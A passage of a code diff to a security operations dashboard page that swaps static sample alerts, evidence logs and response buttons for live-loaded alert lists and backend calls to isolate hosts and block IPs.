-                                <div style="font-size:.75rem;color:var(--text-muted,#6b7280);">Source: 192.168.1.105 &middot; MAC: 00:1A:2B:3C:4D:5E &middot; 14:22:10 UTC</div>
-                            </div>
-                        </div>
-                        <div style="display:flex;align-items:center;gap:.5rem;flex-shrink:0;">
-                            <button class="classif-btn tp-btn active" data-classif="tp" data-alert="inv-501" title="Mark as True Positive">🔴 True Positive</button>
-                            <button class="classif-btn fp-btn" data-classif="fp" data-alert="inv-501" title="Mark as False Positive">🟢 False Positive</button>
-                            <span class="drawer-arrow" data-for="drawer-501" style="font-size:.8rem;color:var(--text-muted,#6b7280);margin-left:.25rem;">▼</span>
-                        </div>
-                    </div>
-                    <div class="detail-drawer open" id="drawer-501">
-                        <div class="detail-grid">
-                            <dl class="detail-item"><dt>Source IP</dt><dd>192.168.1.105</dd></dl>
-                            <dl class="detail-item"><dt>Source MAC</dt><dd>00:1A:2B:3C:4D:5E</dd></dl>
-                            <dl class="detail-item"><dt>Target asset</dt><dd>AUTH-GATEWAY</dd></dl>
-                            <dl class="detail-item"><dt>MITRE ATT&amp;CK</dt><dd>T1110.001 &middot; Brute Force</dd></dl>
-                            <dl class="detail-item"><dt>First seen</dt><dd>14:22:10 UTC</dd></dl>
-                            <dl class="detail-item"><dt>Attempts</dt><dd>12 in 4 min</dd></dl>
-                        </div>
-                        <p style="font-size:.8rem;font-weight:600;margin:.5rem 0 .4rem;color:var(--text-secondary,#9ca3af);">EVIDENCE LOG</p>
-                        <div class="evidence-log">
-                            <span class="log-warn">[14:18:02]</span> Failed login — user: admin &middot; IP: 192.168.1.105<br>
-                            <span class="log-warn">[14:18:44]</span> Failed login — user: admin &middot; IP: 192.168.1.105<br>
-                            <span class="log-warn">[14:19:23]</span> Failed login — user: root &middot; IP: 192.168.1.105<br>
-                            <span class="log-warn">[14:20:11]</span> Failed login — user: administrator &middot; IP: 192.168.1.105<br>
-                            <span class="log-critical">[14:22:10]</span> ALERT triggered: brute-force threshold exceeded (5+)<br>
-                            <span class="log-critical">[14:22:11]</span> Auto-block rule evaluated → IP queued for block<br>
-                            <span class="log-ok">[14:23:00]</span> IP 192.168.1.105 added to block list by Auto-engine
-                        </div>
-                        <div style="margin-top:.85rem;display:flex;gap:.5rem;flex-wrap:wrap;align-items:center;">
-                            <button class="action-btn contain" onclick="socRespond('ALT-501','contain', this)">🛡 Contain endpoint</button>
-                            <button class="action-btn escalate" onclick="socRespond('ALT-501','escalate', this)">🔺 Escalate to IR team</button>
-                            <button type="button" class="table-action" style="margin-left:auto;" onclick="showToast('ALT-501 marked as resolved.')">✓ Mark resolved</button>
-                        </div>
+                    <div>
+                        <h1>Investigate Alerts</h1>
+                        <p class="page-subtitle">Live correlated evidence, MITRE mapping, SOAR containment, and Gemini AI triage.</p>
                     </div>
                 </div>
-
-                <!-- ALT-502 -->
-                <div class="inv-card panel">
-                    <div class="inv-header panel-heading" data-toggle-drawer="drawer-502">
-                        <div class="drawer-toggle-row">
-                            <span class="severity-badge severity-medium" style="flex-shrink:0;"><i></i>Medium</span>
-                            <div>
-                                <div style="font-weight:700;font-size:.95rem;">ALT-502 &mdash; Multiple failed logins</div>
-                                <div style="font-size:.75rem;color:var(--text-muted,#6b7280);">Source: 45.33.21.90 &middot; MAC: 00:25:96:FF:FE:12 &middot; 13:05:44 UTC</div>
-                            </div>
-                        </div>
-                        <div style="display:flex;align-items:center;gap:.5rem;flex-shrink:0;">
-                            <button class="classif-btn tp-btn" data-classif="tp" data-alert="inv-502" title="True Positive">🔴 True Positive</button>
-                            <button class="classif-btn fp-btn" data-classif="fp" data-alert="inv-502" title="False Positive">🟢 False Positive</button>
-                            <span class="drawer-arrow" data-for="drawer-502" style="font-size:.8rem;color:var(--text-muted,#6b7280);margin-left:.25rem;">▶</span>
-                        </div>
-                    </div>
-                    <div class="detail-drawer" id="drawer-502">
-                        <div class="detail-grid">
-                            <dl class="detail-item"><dt>Source IP</dt><dd>45.33.21.90</dd></dl>
-                            <dl class="detail-item"><dt>Source MAC</dt><dd>00:25:96:FF:FE:12</dd></dl>
-                            <dl class="detail-item"><dt>Target asset</dt><dd>AUTH-GATEWAY</dd></dl>
-                            <dl class="detail-item"><dt>MITRE ATT&amp;CK</dt><dd>T1110 &middot; Brute Force</dd></dl>
-                            <dl class="detail-item"><dt>First seen</dt><dd>13:05:44 UTC</dd></dl>
-                            <dl class="detail-item"><dt>Attempts</dt><dd>4 in 10 min</dd></dl>
-                        </div>
-                        <p style="font-size:.8rem;font-weight:600;margin:.5rem 0 .4rem;color:var(--text-secondary,#9ca3af);">EVIDENCE LOG</p>
-                        <div class="evidence-log">
-                            <span class="log-warn">[13:00:12]</span> Failed login — user: john.doe &middot; IP: 45.33.21.90<br>
-                            <span class="log-warn">[13:02:38]</span> Failed login — user: john.doe &middot; IP: 45.33.21.90<br>
-                            <span class="log-warn">[13:04:01]</span> Failed login — user: john.doe &middot; IP: 45.33.21.90<br>
-                            <span class="log-warn">[13:05:44]</span> Failed login — user: john.doe &middot; IP: 45.33.21.90<br>
-                            <span class="log-ok">[13:05:44]</span> ALERT triggered: multiple failed logins rule matched
-                        </div>
-                        <div style="margin-top:.85rem;display:flex;gap:.5rem;flex-wrap:wrap;align-items:center;">
-                            <button class="action-btn contain" onclick="socRespond('ALT-502','contain', this)">🛡 Contain endpoint</button>
-                            <button class="action-btn escalate" onclick="socRespond('ALT-502','escalate', this)">🔺 Escalate to IR team</button>
-                            <button type="button" class="table-action" style="margin-left:auto;" onclick="showToast('ALT-502 marked as resolved.')">✓ Mark resolved</button>
-                        </div>
-                    </div>
-                </div>
-
-                <!-- ALT-503 -->
-                <div class="inv-card panel">
-                    <div class="inv-header panel-heading" data-toggle-drawer="drawer-503">
-                        <div class="drawer-toggle-row">
-                            <span class="severity-badge severity-low" style="flex-shrink:0;"><i></i>Low</span>
-                            <div>
-                                <div style="font-weight:700;font-size:.95rem;">ALT-503 &mdash; Unusual sign-in location</div>
-                                <div style="font-size:.75rem;color:var(--text-muted,#6b7280);">Source: 103.28.54.10 &middot; MAC: 3C:52:82:AB:CD:EF &middot; 12:48:03 UTC</div>
-                            </div>
-                        </div>
-                        <div style="display:flex;align-items:center;gap:.5rem;flex-shrink:0;">
-                            <button class="classif-btn tp-btn" data-classif="tp" data-alert="inv-503" title="True Positive">🔴 True Positive</button>
-                            <button class="classif-btn fp-btn active" data-classif="fp" data-alert="inv-503" title="False Positive">🟢 False Positive</button>
-                            <span class="drawer-arrow" data-for="drawer-503" style="font-size:.8rem;color:var(--text-muted,#6b7280);margin-left:.25rem;">▶</span>
-                        </div>
-                    </div>
-                    <div class="detail-drawer" id="drawer-503">
-                        <div class="detail-grid">
-                            <dl class="detail-item"><dt>Source IP</dt><dd>103.28.54.10</dd></dl>
-                            <dl class="detail-item"><dt>Source MAC</dt><dd>3C:52:82:AB:CD:EF</dd></dl>
-                            <dl class="detail-item"><dt>Target asset</dt><dd>PORTAL-01</dd></dl>
-                            <dl class="detail-item"><dt>MITRE ATT&amp;CK</dt><dd>T1078 &middot; Valid Accounts</dd></dl>
-                            <dl class="detail-item"><dt>First seen</dt><dd>12:48:03 UTC</dd></dl>
-                            <dl class="detail-item"><dt>Location</dt><dd>Cairo, EG (new)</dd></dl>
-                        </div>
-                        <p style="font-size:.8rem;font-weight:600;margin:.5rem 0 .4rem;color:var(--text-secondary,#9ca3af);">EVIDENCE LOG</p>
-                        <div class="evidence-log">
-                            <span class="log-ok">[12:48:03]</span> Successful login — user: saliem &middot; IP: 103.28.54.10<br>
-                            <span class="log-warn">[12:48:03]</span> Login from new geolocation: Cairo, EG (previous: Alexandria, EG)<br>
-                            <span class="log-ok">[12:48:03]</span> ALERT triggered: unusual sign-in location<br>
-                            <span class="log-ok">[12:49:00]</span> User confirmed identity via MFA challenge → access granted<br>
-                            <span class="log-ok">[12:50:12]</span> Analyst note: user travelling — classified as FALSE POSITIVE
-                        </div>
-                        <div style="margin-top:.85rem;display:flex;gap:.5rem;align-items:center;">
-                            <button type="button" class="table-action" style="margin-left:auto;" onclick="showToast('ALT-503 marked as resolved.')">✓ Mark resolved</button>
-                        </div>
-                    </div>
+                <div id="soc-investigate-list">
+                    <div class="panel" style="padding:1.5rem;text-align:center;color:var(--text-muted);">Loading live incident evidence...</div>
                 </div>
             </section>
 
             <!-- ═══════════════════════════════ RESPOND ═══════════════════════════════════ -->
             <section class="view-panel secondary-view" id="view-soc-respond" data-view="soc-respond" hidden>
                 <div class="page-heading">
-                    <div><div class="eyebrow"><span class="eyebrow-mark"></span> CONTAIN · ESCALATE · RECOVER</div><h1>Respond to threats</h1><p class="page-description">Follow company procedures to contain attacks or escalate them to the right team. Actions are fully reversible.</p></div>
-                    <button type="button" class="action-btn" id="btn-reset-respond" onclick="socResetAllActions()" style="background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.14);color:#a3a3a3;font-size:12px;padding:7px 14px;border-radius:6px;cursor:pointer;">↺ Reset all response actions</button>
+                    <h1>Respond to Threats</h1>
+                    <button type="button" class="button button-secondary" id="btn-reset-respond" onclick="socResetAllActions()">↺ Reset all response actions</button>
                 </div>
 
                 <!-- LIVE CONTAINMENT OVERVIEW STATUS -->
                 <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:12px;margin-bottom:16px;">
-                    <div style="padding:12px 14px;background:#181818;border:1px solid rgba(255,255,255,.08);border-radius:8px;">
-                        <div style="font-size:10px;font-weight:700;color:#737373;text-transform:uppercase;letter-spacing:1px;margin-bottom:5px;">Endpoint Status</div>
-                        <div style="display:flex;align-items:center;justify-content:space-between;">
-                            <span class="mono" style="font-size:12px;color:#f5f5f5;">ENG-LAP-042</span>
-                            <div id="status-endpoint-badge"><span class="admin-badge badge-admin-green">Connected / Online</span></div>
+                    <div style="padding:12px 14px;background:var(--surface);border:1px solid var(--border);border-radius:6px;">
+                        <div style="font-size:10px;font-weight:700;color:var(--text-muted);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:6px;">Endpoint Status</div>
+                        <div style="display:flex;align-items:center;justify-content:space-between;gap:8px;">
+                            <span class="mono" id="respond-endpoint-label" style="font-size:12px;color:var(--text-primary);">linux-gateway-02</span>
+                            <div id="status-endpoint-badge"><span class="badge badge-state-active">ONLINE</span></div>
                         </div>
                     </div>
-                    <div style="padding:12px 14px;background:#181818;border:1px solid rgba(255,255,255,.08);border-radius:8px;">
-                        <div style="font-size:10px;font-weight:700;color:#737373;text-transform:uppercase;letter-spacing:1px;margin-bottom:5px;">Firewall Filter</div>
-                        <div style="display:flex;align-items:center;justify-content:space-between;">
-                            <span class="mono" style="font-size:12px;color:#f5f5f5;">192.168.1.105</span>
-                            <div id="status-ip-badge"><span class="admin-badge badge-admin-green">Allowed / Monitored</span></div>
+                    <div style="padding:12px 14px;background:var(--surface);border:1px solid var(--border);border-radius:6px;">
+                        <div style="font-size:10px;font-weight:700;color:var(--text-muted);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:6px;">Firewall Filter</div>
+                        <div style="display:flex;align-items:center;justify-content:space-between;gap:8px;">
+                            <span class="mono" id="respond-ip-label" style="font-size:12px;color:var(--text-primary);">--</span>
+                            <div id="status-ip-badge"><span class="badge badge-state-active">ALLOWED</span></div>
                         </div>
                     </div>
-                    <div style="padding:12px 14px;background:#181818;border:1px solid rgba(255,255,255,.08);border-radius:8px;">
-                        <div style="font-size:10px;font-weight:700;color:#737373;text-transform:uppercase;letter-spacing:1px;margin-bottom:5px;">Incident Escalation</div>
-                        <div style="display:flex;align-items:center;justify-content:space-between;">
-                            <span class="mono" style="font-size:12px;color:#f5f5f5;">ALT-501</span>
-                            <div id="status-ir-badge"><span class="admin-badge badge-admin-gray">Standard SOC Tier 1</span></div>
+                    <div style="padding:12px 14px;background:var(--surface);border:1px solid var(--border);border-radius:6px;">
+                        <div style="font-size:10px;font-weight:700;color:var(--text-muted);text-transform:uppercase;letter-spacing:0.06em;margin-bottom:6px;">Incident Escalation</div>
+                        <div style="display:flex;align-items:center;justify-content:space-between;gap:8px;">
+                            <span class="mono" id="respond-alert-label" style="font-size:12px;color:var(--text-primary);">--</span>
+                            <div id="status-ir-badge"><span class="badge badge-neutral">Standard SOC Tier 1</span></div>
                         </div>
                     </div>
                 </div>
 
                 <div class="respond-card">
-                    <div class="respond-card-icon icon-red">🔥</div>
                     <div class="respond-body">
                         <h4>Immediate containment</h4>
-                        <p>Isolate affected endpoints and block malicious IPs before the threat spreads further. Click any action again to reconnect or unblock.</p>
-                        <div class="respond-actions">
-                            <button class="action-btn contain" id="btn-contain-endpoint" onclick="socContainAction(this,'ENG-LAP-042')">🛡 Isolate ENG-LAP-042</button>
-                            <button class="action-btn contain" id="btn-block-ip" onclick="socContainAction(this,'192.168.1.105')">⊘ Block 192.168.1.105</button>
+                        <p>Select an active host or source IP from live telemetry to isolate endpoints or apply a firewall block rule.</p>
+                        <div style="display:flex;gap:10px;flex-wrap:wrap;margin-bottom:10px;">
+                            <label class="table-filter" style="flex:1;min-width:180px;">Target Host
+                                <select id="respond-host-select" aria-label="Target host for isolation"></select>
+                            </label>
+                            <label class="table-filter" style="flex:1;min-width:180px;">Source IP
+                                <select id="respond-ip-select" aria-label="Source IP for firewall containment"></select>
+                            </label>
                         </div>
-                        <p style="font-size:.78rem;font-weight:600;color:var(--text-muted,#6b7280);margin:.25rem 0 .35rem;">RESPONSE CHECKLIST</p>
+                        <div class="respond-actions">
+                            <button class="action-btn contain" id="btn-contain-endpoint" onclick="socContainAction(this, document.getElementById('respond-host-select').value || 'linux-gateway-02')">Isolate Host</button>
+                            <button class="action-btn contain" id="btn-block-ip" onclick="socContainAction(this, document.getElementById('respond-ip-select').value)">Block IP</button>
+                        </div>
+                        <p style="font-size:.78rem;font-weight:600;color:var(--text-muted);margin:.25rem 0 .35rem;">RESPONSE CHECKLIST</p>
                         <label class="checklist-item"><input type="checkbox" id="chk-confirm-systems"> Confirm which systems are affected</label>
                         <label class="checklist-item"><input type="checkbox" id="chk-isolate-endpoint"> Isolate compromised endpoint from network</label>
                         <label class="checklist-item"><input type="checkbox" id="chk-block-ip"> Block attacker IP at firewall / block list</label>
@@ -734,14 +382,18 @@
                     </div>
                 </div>
                 <div class="respond-card">
-                    <div class="respond-card-icon icon-amber">🔺</div>
                     <div class="respond-body">
                         <h4>Escalate to IR team</h4>
-                        <p>When a threat exceeds your authority or requires additional expertise, escalate immediately to the Incident Response team. Click again to recall escalation.</p>
-                        <div class="respond-actions">
-                            <button class="action-btn escalate" id="btn-escalate-ir" onclick="socEscalateAction(this)">🔺 Escalate ALT-501 to IR team</button>
+                        <p>Escalate a high-impact alert to Tier-3 Incident Response (P1) or recall escalation back to SOC Tier 1.</p>
+                        <div style="display:flex;gap:10px;flex-wrap:wrap;margin-bottom:10px;">
+                            <label class="table-filter" style="flex:1;min-width:220px;">Incident
+                                <select id="respond-alert-select" aria-label="Select alert to escalate"></select>
+                            </label>
                         </div>
-                        <p style="font-size:.78rem;font-weight:600;color:var(--text-muted,#6b7280);margin:.25rem 0 .35rem;">ESCALATION CHECKLIST</p>
+                        <div class="respond-actions">
+                            <button class="action-btn escalate" id="btn-escalate-ir" onclick="socEscalateAction(this)">Escalate to IR team</button>
+                        </div>
+                        <p style="font-size:.78rem;font-weight:600;color:var(--text-muted);margin:.25rem 0 .35rem;">ESCALATION CHECKLIST</p>
                         <label class="checklist-item"><input type="checkbox" id="chk-escalate-tp"> Classify alert as True Positive before escalating</label>
                         <label class="checklist-item"><input type="checkbox" id="chk-escalate-doc"> Document all evidence and timeline in incident report</label>
                         <label class="checklist-item"><input type="checkbox" id="chk-escalate-notify"> Notify IR team lead via secure channel</label>
@@ -749,7 +401,6 @@
                     </div>
                 </div>
                 <div class="respond-card">
-                    <div class="respond-card-icon icon-teal">🔄</div>
                     <div class="respond-body">
                         <h4>Recovery &amp; post-incident</h4>
                         <p>After containment, restore services and verify systems are clean before returning them to production.</p>
@@ -765,7 +416,7 @@
             <!-- ═══════════════════════════════ REPORT & IMPROVE ══════════════════════════ -->
             <section class="view-panel secondary-view" id="view-soc-report" data-view="soc-report" hidden>
                 <div class="page-heading">
-                    <div><div class="eyebrow"><span class="eyebrow-mark"></span> DOCUMENT · IMPROVE · LEARN</div><h1>Report &amp; improve security</h1><p class="page-description">Document incidents, identify attack patterns, and help improve detection rules.</p></div>
+                    <h1>Report &amp; Improve</h1>
                 </div>
                 <div style="display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;" class="report-grid">
                     <article class="panel secondary-panel report-form">
@@ -773,7 +424,7 @@
                         <div style="padding:0 0 1rem;">
                             <div class="field" style="margin-bottom:.75rem;">
                                 <label for="rpt-alert-id" style="font-size:.78rem;display:block;margin-bottom:.3rem;">Alert ID / Incident reference</label>
-                                <input type="text" id="rpt-alert-id" placeholder="e.g. ALT-501" style="width:100%;box-sizing:border-box;background:var(--surface,#121212);border:1px solid var(--border,rgba(255,255,255,.08));border-radius:6px;color:var(--text-primary,#f5f5f5);padding:.5rem .75rem;font-size:.85rem;font-family:inherit;">
+                                <input type="text" id="rpt-alert-id" placeholder="e.g. ALT-501" style="width:100%;box-sizing:border-box;background:var(--bg-base);border:1px solid var(--border);border-radius:6px;color:var(--text-primary);padding:.5rem .75rem;font-size:.85rem;font-family:inherit;">
                             </div>
                             <div class="field" style="margin-bottom:.75rem;">
                                 <label for="rpt-pattern" style="font-size:.78rem;display:block;margin-bottom:.3rem;">Attack pattern observed</label>
@@ -801,25 +452,21 @@
                     </article>
                     <div>
                         <article class="panel secondary-panel" style="margin-bottom:1.2rem;">
-                            <div class="panel-heading"><div><div class="panel-title-row"><span class="section-mark"></span><h2>Incident log</h2></div><p>Filed reports for this session.</p></div></div>
+                            <div class="panel-heading"><div><div class="panel-title-row"><span class="section-mark"></span><h2>Incident log</h2></div><p>Reports persisted in the OBSIDIAN SIEM database.</p></div></div>
                             <div id="report-entries" style="padding:0 0 .5rem;">
-                                <div class="report-entry">
-                                    <strong>ALT-503 — Unusual sign-in location</strong> &middot; <span style="color:var(--fp-color);font-size:.75rem;font-weight:700;">FALSE POSITIVE</span>
-                                    <p style="margin:.2rem 0 0;color:var(--text-secondary,#9ca3af);">User was travelling; confirmed MFA. No action required. Detection rule tuned to whitelist VPN exit nodes.</p>
-                                    <div class="report-meta">Filed by <strong data-account-name>Analyst</strong> &middot; 12:55 UTC</div>
-                                </div>
+                                <div class="report-entry" style="color:var(--text-muted);">Loading filed incident reports...</div>
                             </div>
                         </article>
                         <article class="panel secondary-panel">
                             <div class="panel-heading"><div><div class="panel-title-row"><span class="section-mark"></span><h2>Identified attack patterns</h2></div><p>Patterns spotted across recent incidents.</p></div></div>
                             <div id="pattern-tags" style="padding:.25rem 0 .75rem;">
-                                <span class="pattern-tag">🔓 Brute force</span>
-                                <span class="pattern-tag">📍 Geo anomaly</span>
-                                <span class="pattern-tag">🕐 Off-hours login</span>
-                                <span class="pattern-tag">⚡ High failure rate</span>
+                                <span class="pattern-tag">Brute force</span>
+                                <span class="pattern-tag">Geo anomaly</span>
+                                <span class="pattern-tag">Off-hours login</span>
+                                <span class="pattern-tag">High failure rate</span>
                             </div>
-                            <p style="font-size:.8rem;font-weight:600;margin:.25rem 0 .5rem;color:var(--text-muted,#6b7280);">DETECTION RULE SUGGESTIONS</p>
-                            <div style="font-size:.82rem;color:var(--text-secondary,#9ca3af);line-height:1.8;">
+                            <p style="font-size:.8rem;font-weight:600;margin:.25rem 0 .5rem;color:var(--text-muted);">DETECTION RULE SUGGESTIONS</p>
+                            <div id="rule-suggestions-list" style="font-size:.82rem;color:var(--text-secondary);line-height:1.8;">
                                 <div>&bull; Lower brute-force threshold: 5 → 3 failed attempts within 2 min</div>
                                 <div>&bull; Add geo-anomaly alert for logins from new countries</div>
                                 <div>&bull; Flag off-hours logins (22:00–06:00 local) for high-privilege accounts</div>
@@ -847,9 +494,9 @@
         </div>
         <p id="modal-field-desc" class="field-summary-desc"></p>
         <div class="field-summary-stats">
-            <div class="summary-stat-box"><span class="summary-stat-label">Present in</span><strong id="modal-field-present" style="color:#10b981;">0</strong></div>
-            <div class="summary-stat-box"><span class="summary-stat-label">Missing in</span><strong id="modal-field-missing" style="color:#ef4444;">0</strong></div>
-            <div class="summary-stat-box"><span class="summary-stat-label">Coverage</span><strong id="modal-field-coverage" style="color:var(--color-info);">0%</strong></div>
+            <div class="summary-stat-box"><span class="summary-stat-label">Present in</span><strong id="modal-field-present">0</strong></div>
+            <div class="summary-stat-box"><span class="summary-stat-label">Missing in</span><strong id="modal-field-missing">0</strong></div>
+            <div class="summary-stat-box"><span class="summary-stat-label">Coverage</span><strong id="modal-field-coverage">0%</strong></div>
         </div>
         <div class="field-summary-values">
             <h4 id="modal-values-title">Top Values &amp; Distribution (Sampled)</h4>
@@ -863,7 +510,7 @@
 </div>
 
 <div class="toast" id="toast" role="status" aria-live="polite"></div>
-<script src="JS/main.js"></script>
+<script src="JS/main.js?v=20261217b"></script>
 <script>
 (function () {
     'use strict';
@@ -922,65 +569,15 @@
     var initial = window.location.hash.slice(1);
     if (viewNames[initial]) showView(initial);
 
-    /* TP / FP classification */
-    var tpCount = 2, fpCount = 1;
-    function updateCounters() {
-        ['dash-tp','dash-fp','al-tp','al-fp'].forEach(function(id) {
-            var el = document.getElementById(id);
-            if (!el) return;
-            el.textContent = id.includes('tp') ? String(tpCount) : String(fpCount);
-        });
+    /* Legacy static listeners removed — SOC Alerts, Investigate, and Respond are driven live by syncSocWithBackend() */
+    var isolatedHosts = new Set();
+    function parseIsoMs(raw) {
+        if (!raw) return NaN;
+        var s = String(raw).trim();
+        if (s.indexOf('T') === -1 && s.indexOf(' ') !== -1) s = s.replace(' ', 'T') + 'Z';
+        else if (s.indexOf('T') !== -1 && s.indexOf('Z') === -1 && s.indexOf('+') === -1) s += 'Z';
+        return new Date(s).getTime();
     }
-    document.addEventListener('click', function(e) {
-        var btn = e.target.closest('.classif-btn');
-        if (!btn) return;
-        var alertId = btn.dataset.alert;
-        var type = btn.dataset.classif;
-        var siblings = document.querySelectorAll('[data-alert="' + alertId + '"]');
-        var wasActive = btn.classList.contains('active');
-        siblings.forEach(function(s) {
-            if (s.classList.contains('active') && s !== btn) {
-                if (s.dataset.classif === 'tp') tpCount = Math.max(0, tpCount - 1);
-                else fpCount = Math.max(0, fpCount - 1);
-            }
-            s.classList.remove('active');
-        });
-        if (!wasActive) {
-            btn.classList.add('active');
-            if (type === 'tp') tpCount++;
-            else fpCount++;
-            showToast('Alert classified as ' + (type === 'tp' ? '🔴 True Positive' : '🟢 False Positive') + '.');
-        } else { showToast('Classification cleared.'); }
-        updateCounters();
-    });
-
-    /* Drawer toggles */
-    document.querySelectorAll('[data-toggle-drawer]').forEach(function(header) {
-        header.addEventListener('click', function(e) {
-            if (e.target.closest('.classif-btn')) return;
-            var id = header.dataset.toggleDrawer;
-            var drawer = document.getElementById(id);
-            var arrow = document.querySelector('[data-for="' + id + '"]');
-            if (!drawer) return;
-            var open = drawer.classList.toggle('open');
-            if (arrow) arrow.textContent = open ? '▼' : '▶';
-        });
-    });
-
-    /* Alert resolve */
-    document.querySelectorAll('[data-resolve]').forEach(function(btn) {
-        btn.addEventListener('click', function() {
-            var row = btn.closest('tr');
-            var status = row && row.querySelector('[data-alert-status]');
-            if (!status) return;
-            status.className = 'badge badge-success'; status.textContent = 'Resolved';
-            btn.remove(); showToast('Alert ' + btn.dataset.resolve + ' marked as resolved.');
-            var open = document.querySelectorAll('#full-alerts-table [data-alert-status]:not(.badge-success)').length;
-            ['dash-open','al-open','nav-open-count'].forEach(function(id) {
-                var el = document.getElementById(id); if (el) el.textContent = String(open);
-            });
-        });
-    });
 
     /* Table search + filter */
     function refreshTable(table) {
@@ -995,193 +592,120 @@
             var mf = filters.every(function(f) { var c = row.cells[+f.dataset.filterColumn]; return c && c.textContent.trim().toLowerCase().includes(f.value.trim().toLowerCase()); });
             row.hidden = !(ms && mf); if (!row.hidden) visible++;
         });
-        if (search && search.dataset.emptyState) { var es = document.querySelector(search.dataset.emptyState); if (es) es.hidden = visible > 0; }
+        if (search && search.dataset.emptyState) { var es = document.querySelector(search.dataset.emptyState); if (es) es.hidden = rows.length === 0 || visible > 0; }
     }
+    window.__socRefreshAlertTable = function() {
+        refreshTable(document.getElementById('full-alerts-table'));
+    };
     document.querySelectorAll('[data-search-input]').forEach(function(i) {
         i.addEventListener('input', function() { refreshTable(document.querySelector(i.dataset.searchInput)); });
-        refreshTable(document.querySelector(i.dataset.searchInput));
     });
     document.querySelectorAll('[data-table-filter]').forEach(function(f) {
         f.addEventListener('change', function() { refreshTable(document.querySelector(f.dataset.tableFilter)); });
     });
 
-    /* Respond actions with reversible toggle */
-    window.socRespond = function(id, action, btn) {
-        var u = sessionStorage.getItem('miniSiemUsername') || 'soc';
-        if (action === 'contain') {
-            var isContained = btn && btn.classList.contains('active-contain');
-            if (!isContained) {
-                if (btn) {
-                    btn.classList.add('active-contain');
-                    btn.textContent = '✓ ' + id + ' Contained (Click to Release)';
-                }
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'ALERT_CONTAIN', id + ' endpoint containment initiated', 'Success');
-                }
-                showToast('🛡 ' + id + ': Host contained and isolated from network.');
-            } else {
-                if (btn) {
-                    btn.classList.remove('active-contain');
-                    btn.textContent = '🛡 Contain endpoint';
-                }
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'HOST_RELEASE', id + ' endpoint containment released', 'Success');
-                }
-                showToast('✓ ' + id + ': Host containment lifted and returned to normal.');
-            }
-        } else {
-            var isEscalated = btn && btn.classList.contains('active-escalate');
-            if (!isEscalated) {
-                if (btn) {
-                    btn.classList.add('active-escalate');
-                    btn.textContent = '✓ ' + id + ' Escalated (Click to Recall)';
-                }
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'ALERT_ESCALATE', id + ' escalated to Tier 3 IR team', 'Success');
-                }
-                showToast('🔺 ' + id + ': Escalated to Incident Response team.');
-            } else {
-                if (btn) {
-                    btn.classList.remove('active-escalate');
-                    btn.textContent = '🔺 Escalate to IR team';
-                }
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'INCIDENT_DEESCALATE', id + ' escalation recalled to SOC queue', 'Success');
-                }
-                showToast('✓ ' + id + ': Escalation recalled to SOC Tier 1.');
-            }
+    /* Live Respond actions synced to SQLite */
+    window.socContainAction = async function(btn, target) {
+        var targetVal = String(target || '').trim();
+        if (!targetVal || targetVal === '--') {
+            showToast('Select a valid host or IP target first.');
+            return;
         }
-    };
-
-    window.socContainAction = function(btn, target) {
-        var u = sessionStorage.getItem('miniSiemUsername') || 'soc';
-        var isEndpoint = target.indexOf('LAP') !== -1 || target.indexOf('ENG') !== -1;
-        var isBlocked = btn.classList.contains('active-contain');
-
-        if (!isBlocked) {
-            btn.classList.add('active-contain');
-            btn.textContent = '✓ ' + target + ' ' + (isEndpoint ? 'Isolated' : 'Blocked') + ' · Click to Reconnect / Undo';
-            if (isEndpoint) {
+        var isIp = /^\d{1,3}(\.\d{1,3}){3}$/.test(targetVal) || targetVal.includes(':');
+        if (!isIp) {
+            if (isolatedHosts.has(targetVal)) {
+                isolatedHosts.delete(targetVal);
+                showToast(targetVal + ' network isolation lifted. Host reconnected.');
+            } else {
+                isolatedHosts.add(targetVal);
+                showToast(targetVal + ' isolated from production VLAN.');
                 var chk = document.getElementById('chk-isolate-endpoint');
                 if (chk) chk.checked = true;
-                var badge = document.getElementById('status-endpoint-badge');
-                if (badge) badge.innerHTML = '<span class="admin-badge badge-admin-red">● Isolated from LAN</span>';
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'HOST_ISOLATE', 'Endpoint isolation active: ' + target, 'Success');
-                }
-                showToast('🛡 ' + target + ' is now isolated. All network traffic blocked.');
-            } else {
-                var chkIp = document.getElementById('chk-block-ip');
-                if (chkIp) chkIp.checked = true;
-                var badgeIp = document.getElementById('status-ip-badge');
-                if (badgeIp) badgeIp.innerHTML = '<span class="admin-badge badge-admin-red">● Blocked at Firewall</span>';
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'IP_BLOCK', 'Firewall drop rule applied to ' + target, 'Success');
-                }
-                showToast('⊘ ' + target + ' blocked at firewall perimeter.');
             }
-        } else {
-            // Revert / return back
-            btn.classList.remove('active-contain');
-            btn.textContent = isEndpoint ? '🛡 Isolate ' + target : '⊘ Block ' + target;
-            if (isEndpoint) {
-                var chk2 = document.getElementById('chk-isolate-endpoint');
-                if (chk2) chk2.checked = false;
-                var badge2 = document.getElementById('status-endpoint-badge');
-                if (badge2) badge2.innerHTML = '<span class="admin-badge badge-admin-green">Connected / Online</span>';
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'HOST_RELEASE', 'Endpoint isolation lifted: ' + target, 'Success');
-                }
-                showToast('✓ ' + target + ' network isolation lifted. Host reconnected.');
-            } else {
-                var chkIp2 = document.getElementById('chk-block-ip');
-                if (chkIp2) chkIp2.checked = false;
-                var badgeIp2 = document.getElementById('status-ip-badge');
-                if (badgeIp2) badgeIp2.innerHTML = '<span class="admin-badge badge-admin-green">Allowed / Monitored</span>';
-                if (window.SiemAudit) {
-                    window.SiemAudit.log(u, 'soc', 'IP_UNBLOCK', 'Firewall block removed for ' + target, 'Success');
-                }
-                showToast('✓ ' + target + ' unblocked and allowed through firewall.');
+            if (typeof window.__socRenderRespondControls === 'function') window.__socRenderRespondControls();
+            return;
+        }
+        var blockedSet = window.__socBlockedIpSet || new Set();
+        var isBlocked = blockedSet.has(targetVal);
+        try {
+            var res = await fetch('api/alert_action.php', {
